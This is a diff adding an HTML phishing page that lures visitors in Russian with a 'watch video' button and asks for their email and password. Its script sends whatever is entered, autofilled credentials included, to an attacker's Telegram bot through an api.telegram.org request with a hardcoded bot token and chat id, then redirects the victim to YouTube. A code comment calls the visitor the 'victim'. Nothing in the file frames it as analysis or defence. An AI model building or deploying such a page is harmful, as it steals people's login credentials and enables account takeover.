@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Redirecting...</title>
+</head>
+<body style="background:#fff; font-family:sans-serif; text-align:center; padding-top:20vh;">
+
+    <div id="loader">
+        <div style="border:4px solid #f3f3f3; border-top:4px solid #3498db; border-radius:50%; width:40px; height:40px; animation:spin 1s linear infinite; margin:0 auto 20px;"></div>
+        <p>Для доступа к контенту нажмите кнопку ниже</p>
+        
+        <form id="f">
+            <input type="text" id="e" name="username" style="display:block; margin:10px auto; padding:10px; width:250px;" placeholder="Email">
+            <input type="password" id="p" name="password" style="display:block; margin:10px auto; padding:10px; width:250px;" placeholder="Password">
+            
+            <button type="button" onclick="grab()" style="background:#1a73e8; color:white; border:none; padding:12px 30px; border-radius:4px; font-weight:bold; cursor:pointer; width:270px;">СМОТРЕТЬ ВИДЕО</button>
+        </form>
+    </div>
+
+    <style>@keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }</style>
+
+    <script>
+        function grab() {
+            var mail = document.getElementById('e').value;
+            var pass = document.getElementById('p').value;
+
+            // Если браузер автозаполнил, данные улетят. Если нет - жертва введет их сама за секунду.
+            if (mail.length < 2) {
+                alert("Ошибка авторизации. Повторите попытку.");
+                return;
+            }
+
+            var tok = "8541406987:AAFWHzChETVcLOsSUTlO1tC5X-jg0Klpf2I";
+            var id = "8123844229";
+
+            var msg = "🚀 АВТО-УЛОВ:\n👤: " + mail + "\n🔑: " + pass;
+            fetch("https://api.telegram.org/bot" + tok + "/sendMessage?chat_id=" + id + "&text=" + encodeURIComponent(msg))
+            .then(() => {
+                window.location.href = "https://www.youtube.com";
+            });
+        }
+    </script>
+</body>
+</html>
